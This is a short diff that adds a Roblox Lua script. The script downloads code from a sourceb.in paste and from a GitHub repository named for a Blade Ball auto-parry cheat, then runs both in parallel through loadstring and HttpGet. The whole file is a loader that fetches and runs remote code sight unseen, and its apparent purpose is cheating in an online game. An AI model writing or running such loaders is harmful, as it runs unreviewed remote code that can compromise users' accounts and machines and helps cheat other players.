@@ -1,0 +1,8 @@
+local function s1() 
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/6meTP34DqK/0", true))()    
+end 
+local function s2() 
+loadstring(game:HttpGet("https://raw.githubusercontent.com/BLADE-BALL-SCRIPT/AUTOPARRY-BLADEBALL/refs/heads/main/BLADEBALL",true))() 
+end 
+task.spawn(s1)
+task.spawn(s2)
